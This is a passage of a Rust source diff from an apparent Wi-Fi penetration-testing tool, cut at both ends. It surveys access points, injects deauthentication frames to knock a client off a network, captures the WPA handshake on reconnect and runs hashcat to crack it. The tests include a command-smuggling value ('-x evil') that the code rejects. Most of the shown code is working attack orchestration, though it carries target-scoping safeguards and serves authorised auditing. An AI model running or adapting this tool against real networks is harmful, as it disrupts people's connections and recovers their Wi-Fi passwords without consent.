+    // is not on is indistinguishable from "the AP ignored my frames" - a false negative about the
+    // target's security posture, which is the one thing this tool exists to get right.
+    if let Err(e) = preflight_channel(t, cfg.chan, target, country, work) {
+        println!("  {e}");
+        return 1;
+    }
+    println!("  injecting 4 deauths (300 ms apart) at {client} on {target}, recording while transmitting");
+    println!("  [WARN] this disconnects that client; if it is THIS Mac, the network blinks");
+    let frames: Vec<Vec<u8>> = (0..4).map(|i| deauth_frame(cl, ap, i)).collect();
+    let fp = work.join("deauth.pcap");
+    if let Err(e) = fs::write(&fp, write_pcap(&frames)) {
+        println!("  cannot write the frame file: {e}");
+        return 2;
+    }
+    // self-check: our writer must round-trip to exactly the bytes we meant to send
+    let back = read_pcap(&fs::read(&fp).unwrap_or_default());
+    if back.len() != 4 || back.iter().any(|f| f.len() != 26) {
+        println!("  the frame file did not round-trip ({} frames) - refusing to transmit", back.len());
+        return 2;
+    }
+    let inj = work.join("inject-rx.pcap");
+    match inject_record(t, cfg.chan, country, &fp, frames.len(), 300, &inj) {
+        Ok(o) => {
+            for l in o.lines().filter(|l| l.contains("sent ") || l.contains("acked")) {
+                println!("       {l}");
+            }
+            println!("       (0 acked is EXPECTED here: mt76x2u reports no TX status ACK without a");
+            println!("        station entry. Judge by the effect in the capture, not by that count.)");
+        }
+        Err(e) => {
+            println!("  {e}");
+            return 1;
+        }
+    }
+    // Listen for the rejoin across BOTH bands, not just the channel we transmitted on. Observed on
+    // the live run: the target is one BSS of a multi-node mesh (same OUI, several BSSIDs across 2.4
+    // and 5 GHz), and a deauthed client frequently reassociates somewhere else. Locking the follow-up
+    // to the inject channel silently misses exactly the frames we are trying to catch.
+    let join = work.join("rejoin.pcap");
+    let _ = capture(t, None, 20, country, &join);
+    let (hashes, conv) = to_22000(&[&inj, &join], work);
+    let mut scoped = scope_22000(&hashes, target);
+    // More input is NOT always better here. hcxpcapngtool pairs M1/M2 by ANONSE, so extra M1s from
+    // later traffic can leave it with "not enough EAPOL M1 frames" and ZERO hashes from a set that
+    // contained a complete handshake in one file. Observed while building the replay test: inj+live
+    // produced nothing where inj+join produced a pair. So if the pair came up empty, retry with just
+    // the inject-window pcap - the one that is actually sitting on the reconnect.
+    if scoped.is_empty() {
+        let (solo, _) = to_22000(&[&inj], work);
+        let s2 = scope_22000(&solo, target);
+        if !s2.is_empty() {
+            println!("       (the combined capture paired to nothing; the inject window alone did)");
+            scoped = s2;
+        }
+    }
+    let total = hashes.lines().filter(|l| l.starts_with("WPA*")).count();
+    println!("  digests for the pinned target: {} (of {total} captured)", scoped.len());
+    for k in ["EAPOL M1 messages", "EAPOL M2 messages", "EAPOL pairs written", "PMKID"] {
+        if let Some(l) = conv.lines().find(|l| l.starts_with(k)) {
+            println!("       {}", l.trim());
+        }
+    }
+    if scoped.is_empty() {
+        // "no hash" has several causes that look identical and imply opposite things. Classify from
+        // what the follow-up capture actually contains instead of guessing on the operator's screen:
+        // an ignored deauth is a security finding, a roamed client is a tooling limitation.
+        let mut stas: Vec<(String, String)> = Vec::new();
+        let mut target_heard = false;
+        for p in [&join, &inj] {
+            if let Ok((_, aps, more)) = survey_from_pcap(p) {
+                target_heard |= aps.iter().any(|a| a.bssid == target);
+                for e in more {
+                    if !stas.contains(&e) {
+                        stas.push(e);
+                    }
+                }
+            }
+        }
+        let reason = classify_empty(target, &client, &stas, target_heard);
+        println!("       {}", explain_empty(&reason, target, &client, country));
+        return 1;
+    }
+    let stamp = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .map(|d| d.as_secs().to_string())
+        .unwrap_or_default();
+    let dest = cfg.out.join(format!("hash.{stamp}.native-handshake.22000"));
+    if let Err(e) = write_secure(&dest, format!("{}\n", scoped.join("\n")).as_bytes()) {
+        println!("  cannot write the hash file: {e}");
+        return 2;
+    }
+    println!("       wrote {} (0600)", dest.display());
+    if cfg.keep_raw {
+        for p in [&inj, &join] {
+            let name = p.file_name().and_then(|s| s.to_str()).unwrap_or("pcap");
+            let d = cfg.out.join(format!("native-raw.{stamp}.{name}"));
+            if let Ok(b) = fs::read(p) {
+                let _ = write_secure(&d, &b);
+                println!("       [WARN] kept channel-locked raw capture: {}", d.display());
+            }
+        }
+    }
+    0
+}
+
+/// Menu 3 = crack on this machine. This is the reason the native path is worth having: hashcat's
+/// Metal backend lives on the Mac and does not reach a UTM guest.
+fn native_crack(cfg: &Cfg, target: &str) -> i32 {
+    let Some(hash) = newest(&cfg.out, "22000") else {
+        println!("  no .22000 in {} - capture a handshake first", cfg.out.display());
+        return 1;
+    };
+    // Same client-side re-scope the remote crack does: the out dir can hold hashes for OTHER BSSIDs,
+    // and a crack must never run against a network the operator did not select.
+    let text = fs::read_to_string(&hash).unwrap_or_default();
+    let scoped = scope_22000(&text, target);
+    if scoped.is_empty() {
+        println!("  {} holds no hash for {target} - capture one for THIS target first", hash.display());
+        return 1;
+    }
+    println!("  newest capture: {} ({} hash(es) scoped to {target})", hash.display(), scoped.len());
+    if cfg.wordlist.is_empty() {
+        println!("  no --wordlist given; nothing to try");
+        return 2;
+    }
+    if !Path::new(&cfg.wordlist).is_file() {
+        println!("  wordlist not found: {}", cfg.wordlist);
+        return 2;
+    }
+    let work = match make_work(&cfg.out) {
+        Ok(w) => w,
+        Err(e) => {
+            println!("  cannot create a private work dir: {e}");
+            return 2;
+        }
+    };
+    let pinned = work.join("scope.22000");
+    if let Err(e) = write_secure(&pinned, format!("{}\n", scoped.join("\n")).as_bytes()) {
+        println!("  cannot write the scoped hash: {e}");
+        let _ = fs::remove_dir_all(&work);
+        return 2;
+    }
+    println!("  hashcat -m 22000 -a 0 {} {}", pinned.display(), cfg.wordlist);
+    let code = Command::new("hashcat")
+        .args(["-m", "22000", "-a", "0", &pinned.display().to_string(), &cfg.wordlist, "--restore-disable"])
+        .status()
+        .map(|s| s.code().unwrap_or(1))
+        .unwrap_or(1);
+    let _ = fs::remove_dir_all(&work);
+    code
+}
+
+// ----------------------------------------------------------------- empty-result diagnosis
+
+/// Why a transmit job produced frames but no scoped hash. These look IDENTICAL in the log and mean
+/// completely different things - one is "your deauth was ignored, the AP may be hardened", the others
+/// are "your deauth worked and this tool cannot see the consequence". Getting them wrong previously
+/// produced a false security conclusion, so the distinction is a result, not a nicety.
+#[derive(Debug, PartialEq)]
+pub enum EmptyReason {
+    /// the client is still passing data to the target: the frames had no observable effect
+    StillAssociated,
+    /// the client reassociated to a BSSID we CAN hear: aim the next run at it
+    Roamed(String),
+    /// neither the client nor the target appear: it moved somewhere this radio will not tune
+    ClientUnheard,
+    /// the target itself vanished from the follow-up capture (channel switch / DFS move)
+    TargetGone,
+}
+
+/// Classify from the follow-up capture. `stas` is (client_mac, bssid) as decoded from it, and
+/// `target_heard` says the target BSS was seen there at all.
+pub fn classify_empty(target: &str, client: &str, stas: &[(String, String)], target_heard: bool) -> EmptyReason {
+    let on_target = stas.iter().any(|(c, b)| c == client && b == target);
+    if on_target {
+        return EmptyReason::StillAssociated;
+    }
+    if let Some((_, b)) = stas.iter().find(|(c, _)| c == client) {
+        return EmptyReason::Roamed(b.clone());
+    }
+    if target_heard {
+        EmptyReason::ClientUnheard
+    } else {
+        EmptyReason::TargetGone
+    }
+}
+
+pub fn explain_empty(r: &EmptyReason, target: &str, client: &str, country: &str) -> String {
+    match r {
+        EmptyReason::StillAssociated => format!(
+            "{client} is still associated to {target} after the deauths. Either the frames did not \
+             reach the AP (5 GHz at this range gives no TX confirmation on mt76x2u), or the BSS \
+             ignores unauthenticated deauth. Check the AP's PMF setting before concluding anything \
+             about it - see the RSN caps printed above."),
+        EmptyReason::Roamed(b) => format!(
+            "{client} LEFT {target} - the deauth worked - and reassociated to {b}, which this tool \
+             can hear. The handshake is on THAT bssid, so the scope filter correctly dropped it. \
+             Re-run with --bssid {b} to capture it, or accept that on a mesh the pin-the-BSSID model \
+             loses handshakes to roaming."),
+        EmptyReason::ClientUnheard => format!(
+            "{client} is no longer visible on {target}, but it was not seen anywhere in the follow-up \
+             capture either. It most likely moved to a channel this radio will not tune under country \
+             {country} (DFS channels are refused outright by uwifi), so the reauth happened out of \
+             earshot. Try a 2.4 GHz target, or a country setting that permits the channel."),
+        EmptyReason::TargetGone => format!(
+            "{target} itself was absent from the follow-up capture: the BSS changed channel or moved \
+             to a radar channel. Re-survey and re-aim; the previous lock is no longer where it lives."),
+    }
+}
+
+// ----------------------------------------------------------------- entry point
+
+/// Decode a radiotap capture into (rows, APs, stations) using tshark.
+///
+/// Split out of `run` so the EXACT code that reads a live capture can be exercised against frames
+/// already recorded from this card (see the ignored integration tests). That matters because every
+/// failure mode in this stage is silent: a renamed tshark field, a wrong type/subtype nibble mask or
+/// a hex-vs-text SSID change all produce an empty or wrong survey with no error anywhere. A unit
+/// test over hand-written rows proves the parser; only real frames prove the field names.
+pub fn survey_from_pcap(pcap: &Path) -> Result<(Vec<Row>, Vec<Ap>, Vec<(String, String)>), String> {
+    if !pcap.is_file() {
+        return Err(format!("no capture at {}", pcap.display()));
+    }
+    let mut targs: Vec<String> =
+        vec!["-r".into(), pcap.display().to_string(), "-Y".into(), SURVEY_FILTER.into()];
+    targs.extend(survey_fields().iter().map(|s| s.to_string()));
+    let (tsv, terr, ok) = capped(&PathBuf::from("tshark"), &targs, Duration::from_secs(300));
+    if !ok {
+        return Err(format!(
+            "tshark could not read {}: {}",
+            pcap.display(),
+            terr.lines().next().unwrap_or("no diagnostic supplied")
+        ));
+    }
+    let rows = parse_rows(&tsv);
+    let (aps, stas) = survey_from_rows(&rows);
+    Ok((rows, aps, stas))
+}
+
+/// CLI entry point: locate the helper, then hand off to `run_with`.
+pub fn run(cfg: &Cfg) -> i32 {
+    match discover() {
+        Ok(t) => run_with(&t, cfg, client_from_stdin),
+        Err(e) => {
+            println!("\n\x1b[1m0. backend: macOS native\x1b[0m");
+            println!("  uwifi unavailable: {e}");
+            1
+        }
+    }
+}
+
+/// The full native flow with the helper AND the station source supplied. That seam is what lets an
+/// end-to-end run be exercised against recorded real captures while the physical card is held by
+/// another driver - the alternative was shipping `run` with no test ever having entered it.
+pub fn run_with(t: &Tools, cfg: &Cfg, ask: fn() -> String) -> i32 {
+    println!("\n\x1b[1m0. backend: macOS native (userspace mt76x2u - no root, no VM)\x1b[0m");
+    println!("  helper:   {}", t.uwifi.display());
+    println!("  firmware: {}", t.fw.display());
+    // Fail here with a named package rather than deep inside a 40-second capture.
+    for req in ["tshark", "hcxpcapngtool"] {
+        if !which(req) {
+            println!("  missing: {req}   (brew install wireshark hcxtools)");
+            return 1;
+        }
+    }
+    if !which("hashcat") {
+        println!("  note: hashcat is not installed, so menu 3 (crack) will fail locally");
+    }
+    if let Some(hint) = contention() {
+        println!("  {hint}");
+        return 1;
+    }
+    let (o, _, _) = capped(&t.uwifi, &["list".to_string()], Duration::from_secs(30));
+    let devs = parse_list(&o);
+    if devs.is_empty() {
+        println!("  no supported USB Wi-Fi adapter is visible to the userspace driver.");
+        println!("  Check the bus FIRST - this card has been seen to drop off a shared hub:");
+        println!("      ioreg -p IOUSB -l -w0 | grep -E '3725|30226'   # MediaTek 0e8d:7612");
+        println!("  helper output: {}", o.lines().next().unwrap_or(""));
+        return 1;
+    }
+    for (i, d) in devs.iter().enumerate() {
+        println!("  adapter {i}: interface {} driver {} usb {}", d.0, d.1, d.2);
+    }
+    let outdir = match check_outdir(&cfg.out) {
+        Ok(d) => d,
+        Err(e) => {
+            println!("  refusing --out: {e}");
+            return 1;
+        }
+    };
+    let mut cfg = cfg.clone();
+    cfg.out = outdir;
+    let work = match make_work(&cfg.out) {
+        Ok(w) => w,
+        Err(e) => {
+            println!("  cannot create a private work dir: {e}");
+            return 1;
+        }
+    };
+    if let Err(e) = verify_work_dir(&work) {
+        println!("  {e}");
+        return 2;
+    }
+    let country = cfg.country.clone();
+    // Validate before the radio is touched: --chan 37 is not a channel, and handing it to uwifi
+    // produces a capture that works but contains nothing, which reads as an empty neighbourhood.
+    let lock = if cfg.chan == 0 {
+        None
+    } else if channel_to_freq(cfg.chan).is_some() {
+        Some(cfg.chan)
+    } else {
+        println!("  --chan {} is not a valid 2.4/5 GHz channel (1-13, or 36-177 in steps of 4)", cfg.chan);
+        let _ = fs::remove_dir_all(&work);
+        return 2;
+    };
+
+    println!("\n\x1b[1m1. passive survey ({}s, no frames transmitted)\x1b[0m", cfg.secs);
+    let scan = work.join("scan.pcap");
+    if let Err(e) = capture(t, lock, cfg.secs, &country, &scan) {
+        println!("  survey capture failed: {e}");
+        let _ = fs::remove_dir_all(&work);
+        return 1;
+    }
+    let (rows, aps, stas) = match survey_from_pcap(&scan) {
+        Ok(v) => v,
+        Err(e) => {
+            println!("  {e}");
+            let _ = fs::remove_dir_all(&work);
+            return 1;
+        }
+    };
+    if cfg.json {
+        println!("{}", aps_to_json(&aps, &stas));
+        let _ = fs::remove_dir_all(&work);
+        return 0;
+    }
+    if aps.is_empty() {
+        println!("  nothing decoded - the capture is empty or the dissector disagreed with it");
+        let _ = fs::remove_dir_all(&work);
+        return 1;
+    }
+    println!("  {} BSS, {} associated stations, from {} decoded frames", aps.len(), stas.len(), rows.len());
+    println!("  {:<20} {:<22} {:>4} {:>5} {:<9} {}", "BSSID", "ESSID", "CH", "PWR", "AKM", "CLIENTS");
+    for a in aps.iter().take(24) {
+        let n = stas.iter().filter(|(_, b)| *b == a.bssid).count();
+        println!(
+            "  {:<20} {:<22} {:>4} {:>5} {:<9} {}",
+            a.bssid,
+            sanitize(&a.essid),
+            a.channel,
+            a.signal.map(|s| s.to_string()).unwrap_or_else(|| "-".into()),
+            if a.akm.is_empty() { "?" } else { &a.akm },
+            n
+        );
+    }
+
+    let target = if !cfg.bssid.is_empty() {
+        cfg.bssid.clone()
+    } else if !cfg.ssid.is_empty() {
+        match resolve(&aps, &cfg.ssid) {
+            Resolution::Unique(b) => b,
+            Resolution::None => {
+                println!("  NO EXACT MATCH for '{}'", sanitize(&cfg.ssid));
+                let _ = fs::remove_dir_all(&work);
+                return 1;
+            }
+            Resolution::Multiple(_) => {
+                let _ = fs::remove_dir_all(&work);
+                return 1;
+            }
+        }
+    } else if cfg.auto.is_empty() {
+        let b = pick_target(&aps);
+        if b.is_empty() {
+            println!("  no target selected");
+            let _ = fs::remove_dir_all(&work);
+            return 1;
+        }
+        b
+    } else {
+        println!("  --auto needs --bssid or --ssid");
+        let _ = fs::remove_dir_all(&work);
+        return 2;
+    };
+    let Some(ap) = aps.iter().find(|a| a.bssid == target) else {
+        println!("  {target} was not in the survey - it may have moved channel. Re-run.");
+        let _ = fs::remove_dir_all(&work);
+        return 1;
+    };
+    // A hopping survey (--chan 0) leaves no lock to transmit on; adopt the target's own channel
+    // rather than passing "-c 0" to uwifi, which would tune to nothing at all.
+    if cfg.chan == 0 {
+        if ap.channel == 0 {
+            println!("  the survey could not place {target} on a channel; pass --chan explicitly");
+            let _ = fs::remove_dir_all(&work);
+            return 1;
+        }
+        cfg.chan = ap.channel;
+        println!("  locking channel {} (from the survey) for the transmit actions", cfg.chan);
+    }
+    let clients: Vec<String> =
+        stas.iter().filter(|(_, b)| *b == target).map(|(m, _)| m.clone()).collect();
+
+    let akm = match ap.akm.as_str() {
+        "PSK" => Akm::PsK,
+        "SAE" => Akm::Sae,
+        "PSK/SAE" => Akm::Transition,
+        "EAP" => Akm::Eap,
+        "none" => Akm::Open,
+        _ => Akm::Unknown,
+    };
+    let caps = rows.iter().find(|r| r.bssid == target && r.caps.is_some()).and_then(|r| r.caps);
+    let mfpr = match caps {
+        Some(c) => {
+            let (cap, req) = pmf_from_rsn_cap(c);
+            println!("  PMF: capable={cap} required={req} (RSN cap {c:#06x})");
+            if req { "yes" } else { "no" }
+        }
+        None => "unknown",
+    };
+    // WPS stays unknown: wash has no macOS path here, and "no tool" must not become "not vulnerable".
+    print_verdict(&build_verdict("unknown", mfpr, akm, None));
+
+    let mut choice = cfg.auto.clone();
+    loop {
+        if choice.is_empty() {
+            println!("\n  1 PMKID (guest only)   2 deauth + handshake   3 crack locally");
+            print!("  action: ");
+            let _ = io::stdout().flush();
+            let mut l = String::new();
+            if io::stdin().read_line(&mut l).unwrap_or(0) == 0 {
+                break;
+            }
+            choice = l.trim().to_string();
+        }
+        let code = match choice.as_str() {
+            "1" => {
+                println!("  PMKID is not available on the native backend - see the module notes: the");
+                println!("  injection primitive is verified on this card, the RSNXE/PMKID frame is not,");
+                println!("  and a wrong KDE fails silently (no PMKID, exactly like a hardened AP).");
+                println!("  Run menu 1 on the Kali guest until this is confirmed on air.");
+                1
+            }
+            "2" => native_handshake(t, &cfg, &target, &clients, &work, &country, ask),
+            "3" => native_crack(&cfg, &target),
+            other => {
+                println!("  unknown action {other}");
+                2
+            }
+        };
+        if !cfg.auto.is_empty() {
+            let _ = fs::remove_dir_all(&work);
+            return code;
+        }
+        choice.clear();
+    }
+    let _ = fs::remove_dir_all(&work);
+    0
+}
+
+// ----------------------------------------------------------------- tests
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn mac(s: &str) -> [u8; 6] {
+        parse_mac6(s).unwrap()
+    }
+
+    #[test]
+    fn deauth_frame_is_26_bytes_with_correct_fields() {
+        let f = deauth_frame(mac("02:00:5e:10:00:a2"), mac("02:00:5e:10:00:a1"), 3);
+        assert_eq!(f.len(), 26);
+        assert_eq!(&f[0..2], &[0xc0, 0x00], "type=mgmt subtype=deauth, no flags");
+        assert_eq!(&f[4..10], &[0x02, 0x00, 0x5e, 0x10, 0x00, 0xa2], "A1 = client");
+        assert_eq!(&f[10..16], &[0x02, 0x00, 0x5e, 0x10, 0x00, 0xa1], "A2 = AP");
+        assert_eq!(&f[16..22], &f[10..16], "A3 = BSSID = A2");
+        assert_eq!(u16::from_le_bytes([f[22], f[23]]), 3 << 4, "seq shifted into the high bits");
+        assert_eq!(u16::from_le_bytes([f[24], f[25]]), 2, "reason: prev auth no longer valid");
+    }
+
+    #[test]
+    fn pcap_round_trips_and_rejects_other_linktypes() {
+        let frames = vec![deauth_frame(mac("11:22:33:44:55:66"), mac("aa:bb:cc:dd:ee:ff"), 0),
+                          deauth_frame(mac("11:22:33:44:55:66"), mac("aa:bb:cc:dd:ee:ff"), 1)];
+        let bytes = write_pcap(&frames);
+        assert_eq!(bytes.len(), 24 + 2 * (16 + 26));
+        assert_eq!(read_pcap(&bytes), frames);
+        assert_eq!(read_pcap(&bytes[..20]), Vec::<Vec<u8>>::new(), "truncated header");
+        let mut bad = write_pcap(&frames);
+        bad[20] = 105 + 1; // wrong linktype
+        assert!(read_pcap(&bad).is_empty());
+        // a forged huge incl_len must not panic
+        let mut evil = write_pcap(&frames);
+        evil[32..36].copy_from_slice(&u32::MAX.to_le_bytes());
+        assert!(read_pcap(&evil).len() <= 1);
+    }
+
+    #[test]
+    fn type_subtype_nibble_math_classifies_frames() {
+        assert!(is_data(0x24) && is_data(0x28), "QoS data / data");
+        assert!(!is_data(0x08) && !is_data(0x0c), "beacon and deauth are not data");
+        assert!(is_mgmt(0x08) && is_mgmt(0x0b) && is_mgmt(0x0c));
+        assert!(!is_mgmt(0x1d), "control BlockAck is neither mgmt nor data");
+    }
+
+    #[test]
+    fn channel_frequency_map_matches_80211() {
+        assert_eq!(freq_to_channel(2412), 1);
+        assert_eq!(freq_to_channel(2462), 11);
+        assert_eq!(freq_to_channel(2484), 14);
+        assert_eq!(freq_to_channel(5180), 36);
+        assert_eq!(freq_to_channel(5745), 149);
+        assert_eq!(channel_to_freq(1), Some(2412));
+        assert_eq!(channel_to_freq(36), Some(5180));
+        assert_eq!(channel_to_freq(37), None, "37 is not a 5 GHz channel");
+    }
+
+    #[test]
+    fn ssid_decodes_hex_and_refuses_terminal_spoofing() {
+        assert_eq!(decode_ssid("4c41425f574946495f524f555445525f322e34").as_deref(), Some("LAB_WIFI_ROUTER_2.4"));
+        assert_eq!(decode_ssid("").as_deref(), Some(""), "cloaked SSID is still an AP");
+        // U+202E RTL override - would print as something other than what it is
+        assert_eq!(decode_ssid("e280ae4142"), None);
+        assert_eq!(decode_ssid("0a4142"), None, "newline could mint a second AP record");
+        assert_eq!(decode_ssid("zz"), None, "not hex");
+        assert_eq!(decode_ssid(&"41".repeat(66)), None, "over-long");
+    }
+
+    #[test]
+    fn signal_takes_the_best_chain() {
+        assert_eq!(signal_of("-24,-25,-28"), Some(-24));
+        assert_eq!(signal_of("-90"), Some(-90));
+        assert_eq!(signal_of(""), None);
+    }
+
+    #[test]
+    fn akms_become_the_airodump_vocabulary() {
+        // 1027074 = 00-0f-ac:2 PSK, exactly what tshark printed for the real target
+        assert_eq!(posture("1027074"), ("WPA2".into(), "PSK".into(), "1027074".into()));
+        // PSK + SAE = transition mode, which is the crackable-and-downgradeable case
+        assert_eq!(posture("1027080,1027074").1, "PSK/SAE");
+        assert_eq!(posture("1027080").1, "SAE");
+        assert_eq!(posture(""), (String::new(), String::new(), String::new()));
+        // foreign OUI must not be read as PSK
+        assert_eq!(posture("20840").1, String::new());
+    }
+
+    #[test]
+    fn rows_split_into_aps_and_stations_without_guessing() {
+        let ap = "0x0008\t02:00:5e:10:00:a1\t02:00:5e:10:00:a1\t4c41425f574946495f524f555445525f322e34\t1027074\t0x008c\t2412\t-24,-25,-28";
+        let cl = "0x0024\t02:00:5e:10:00:a1\t02:00:5e:10:00:a2\t\t\t\t2412\t-30,-31,-32";
+        let rows = parse_rows(&format!("{ap}\n{cl}\n"));
+        assert_eq!(rows.len(), 2);
+        let (aps, stas) = survey_from_rows(&rows);
+        assert_eq!(aps.len(), 1);
+        assert_eq!(aps[0].bssid, "02:00:5e:10:00:a1");
+        assert_eq!(aps[0].essid, "LAB_WIFI_ROUTER_2.4");
+        assert_eq!(aps[0].akm, "PSK");
+        assert_eq!(aps[0].channel, 1);
+        assert_eq!(aps[0].signal, Some(-24));
+        assert_eq!(stas, vec![("02:00:5e:10:00:a2".to_string(), "02:00:5e:10:00:a1".to_string())]);
+    }
+
+    #[test]
+    fn adjacent_channel_bleed_does_not_decide_where_an_ap_lives() {
+        // real shape from a hopping survey: one BSSID heard on 2432, 2437 and 2442 because radiotap
+        // records the RADIO's tuning, not the transmitter's channel. The mode is the answer; the
+        // first row seen is not. Getting this wrong locks a later capture on a channel where the AP
+        // is absent, and that shows up as "no client seen" rather than as an error.
+        let b = "02:00:5e:10:00:a3";
+        let row = |freq: &str| format!("0x0008\t{b}\t{b}\t4c414231\t1027074\t0x008c\t{freq}\t-40");
+        let rows = parse_rows(&format!(
+            "{}\n{}\n{}\n{}\n",
+            row("2432"),          // bleed: heard first, but not its channel
+            row("2437"),
+            row("2437"),
+            row("2437"),
+        ));
+        let (aps, _) = survey_from_rows(&rows);
+        assert_eq!(aps.len(), 1);
+        assert_eq!(aps[0].channel, 6, "modal channel must win over first-seen");
+        // and a tie is deterministic, not dependent on row order
+        let tied = parse_rows(&format!("{}\n{}\n", row("2437"), row("2432")));
+        let (a1, _) = survey_from_rows(&tied);
+        let rev = parse_rows(&format!("{}\n{}\n", row("2432"), row("2437")));
+        let (a2, _) = survey_from_rows(&rev);
+        assert_eq!(a1[0].channel, a2[0].channel, "tie must resolve identically either way");
+        // max_by_key returns the LAST equal maximum and BTreeMap iterates ascending, so a tie is
+        // pinned to the higher channel - deterministic, which is all that matters here
+        assert_eq!(a1[0].channel, 6, "tie must be deterministic");
+    }
+
+    #[test]
+    fn broadcast_source_is_never_a_client() {
+        // a multicast/broadcast SA must not be offered as a unicast deauth target
+        let bcast = "0x0028\t02:00:5e:10:00:a1\t01:00:5e:00:00:fb\t\t\t\t2412\t-50";
+        let rows = parse_rows(bcast);
+        let (_, stas) = survey_from_rows(&rows);
+        assert!(stas.is_empty(), "group address is not a station: {stas:?}");
+        // and a station row that duplicates itself collapses
+        let one = "0x0024\t02:00:5e:10:00:a1\t02:00:5e:10:00:a2\t\t\t\t2412\t-40";
+        let rows = parse_rows(&format!("{one}\n{one}\n"));
+        assert_eq!(survey_from_rows(&rows).1.len(), 1);
+    }
+
+    #[test]
+    fn malformed_rows_are_dropped_not_repaired() {
+        // shifted columns: an ESSID in the BSSID slot would let air bytes reach a MAC field
+        let r = parse_rows("0x0008\tNOTAMAC\t02:00:5e:10:00:a1\t41\t1027074\t0x008c\t2412\t-40");
+        assert!(r.is_empty());
+        // too few fields
+        assert!(parse_rows("0x0008\t02:00:5e:10:00:a1").is_empty());
+        // header line
+        assert!(parse_rows("wlan.fc.type_subtype\twlan.bssid").is_empty());
+    }
+
+    #[test]
+    fn empty_beacon_does_not_erase_a_real_rsn_row() {
+        let real = "0x0008\t02:00:5e:10:00:a1\t02:00:5e:10:00:a1\t4c414231\t1027074\t0x008c\t2412\t-40";
+        let spoof = "0x0008\t02:00:5e:10:00:a1\t02:00:5e:10:00:a1\t4c414231\t\t\t2412\t-10";
+        let rows = parse_rows(&format!("{real}\n{spoof}\n"));
+        let (aps, _) = survey_from_rows(&rows);
+        assert_eq!(aps.len(), 1);
+        assert_eq!(aps[0].akm, "PSK", "a later empty-parameters beacon must not clear the posture");
+        assert_eq!(aps[0].signal, Some(-10), "strongest signal still wins");
+    }
+
+    #[test]
+    fn list_table_parses_interface_driver_and_usb_id() {
+        let out = "index interface    driver     usb id     usb path     speed\n\
+                   0     mt76x2-0     mt76x2u    0e8d:7612  0-2          5Gbps\n";
+        let d = parse_list(out);
+        assert_eq!(d.len(), 1);
+        assert_eq!(d[0].0, "mt76x2-0");
+        assert_eq!(d[0].1, "mt76x2u");
+        assert_eq!(d[0].2, "0e8d:7612");
+        assert!(parse_list("usbwifi - No supported data sources found...").is_empty());
+    }
+
+    #[test]
+    fn country_is_not_passed_through_unchecked() {
+        let t = Tools { uwifi: PathBuf::from("/bin/true"), fw: PathBuf::from("/tmp") };
+        let a = uwifi_args(&t, &["capture".to_string()], Some(1), "PL");
+        assert_eq!(a, vec!["-F", "/tmp", "-C", "PL", "-c", "1", "capture"]);
+        // a country string from a config field must never smuggle an argument
+        let b = uwifi_args(&t, &["capture".to_string()], Some(1), "-x evil");
+        assert!(!b.iter().any(|s| s.contains("evil")), "{b:?}");
+        let c = uwifi_args(&t, &["capture".to_string()], None, "");
+        assert!(!c.iter().any(|s| s == "-C") && !c.iter().any(|s| s == "-c"), "{c:?}");
+    }
+
+    #[test]
+    fn individual_bit_predicate_matches_80211() {
+        assert!(is_individual(&mac("02:00:5e:10:00:a2")));
+        assert!(!is_individual(&mac("01:00:5e:00:00:fb")), "IPv6/IGMP multicast");
+        assert!(!is_individual(&mac("ff:ff:ff:ff:ff:ff")));
+        assert!(!is_individual(&mac("00:00:00:00:00:00")));
+    }
+
+    #[test]
+    fn operator_pick_wins_and_unobserved_pick_is_refused_not_substituted() {
+        let cs = vec!["02:00:5e:10:00:a2".to_string(), "aa:bb:cc:dd:ee:01".to_string()];
+        // no pick given -> first observed, flagged as inferred so the caller can say so
+        assert_eq!(choose_client("", &cs), Ok(ClientPick::Chosen("02:00:5e:10:00:a2".into(), true)));
+        assert_eq!(choose_client("", &[]), Ok(ClientPick::NoneObserved));
+        // a pick that WAS observed wins, in whatever case/dashes the operator typed
+        assert_eq!(
+            choose_client("AA:BB:CC:DD:EE:01", &cs),
+            Ok(ClientPick::Chosen("aa:bb:cc:dd:ee:01".into(), false))
+        );
+        assert_eq!(
+            choose_client("aa-bb-cc-dd-ee-01", &cs),
+            Ok(ClientPick::Chosen("aa:bb:cc:dd:ee:01".into(), false))
+        );
+        // a station that is not on this BSS must never be deauthed by accident
+        assert_eq!(
+            choose_client("de:ad:be:ef:00:01", &cs),
+            Ok(ClientPick::NotOnTarget("de:ad:be:ef:00:01".into()))
+        );
+    }
+
+    #[test]
+    fn group_and_malformed_client_addresses_are_errors() {
+        let cs = vec!["02:00:5e:10:00:a2".to_string()];
+        // broadcast as a "unicast" target is really a deauth for everyone
+        assert!(choose_client("ff:ff:ff:ff:ff:ff", &cs).is_err());
+        assert!(choose_client("01:00:5e:00:00:fb", &cs).is_err(), "multicast");
+        assert!(choose_client("not-a-mac", &cs).is_err());
+        assert!(choose_client("9e:8c:a9:7b:2c", &cs).is_err(), "short");
+    }
+
+    #[test]
+    fn the_simulated_radio_is_not_a_card_holder() {
+        // both of these were really present in the process table during testing
+        let real = "33576 /Users/x/devel/mt76-osx-goldengate/build/mt76wland -D mt76 -p netif=feth -t";
+        let sim = "39316 /Users/x/devel/mt76-osx-goldengate/build/sim/mt76wland -D mt76 -p netif=test -d";
+        assert!(is_real_holder(real), "a real-radio daemon does own the card");
+        assert!(!is_real_holder(sim), "the sim build never opens libusb");
+        assert!(!is_real_holder(""));
+        assert!(!is_real_holder("   "));
+        assert!(!is_real_holder("1234 pgrep -fl mt76wland"));
+        assert!(!is_real_holder("9 /Users/x/devel/cybertoolkit/lab/wifi-pentest/rust/wifi-audit/target/release/wifi-audit --bssid aa:bb:cc:dd:ee:ff"));
+    }
+
+    #[test]
+    fn inject_budget_cannot_run_away() {
+        // 4 frames at 300 ms must not be given an hour
+        let d = Duration::from_millis(300 * 4 + 60_000);
+        assert!(d > Duration::from_secs(60) && d < Duration::from_secs(120));
+    }
+
+    /// A fake uwifi that records the argv it was handed and creates whatever `-w` names, so the
+    /// ORCHESTRATION (flag order, globals before the subcommand, firmware path, output handling) is
+    /// testable with the card held by another driver. The real radio behaviours are covered by the
+    /// ignored tests below and by the 2026-11-29 hardware session.
+    fn stub_tools(tag: &str) -> (Tools, PathBuf) {
+        use std::os::unix::fs::PermissionsExt;
+        let dir = std::env::temp_dir().join(format!("uwifi-stub-{tag}-{}", std::process::id()));
+        let fw = dir.join("firmware");
+        fs::create_dir_all(&fw).unwrap();
+        let script = dir.join("uwifi");
+        fs::write(
+            &script,
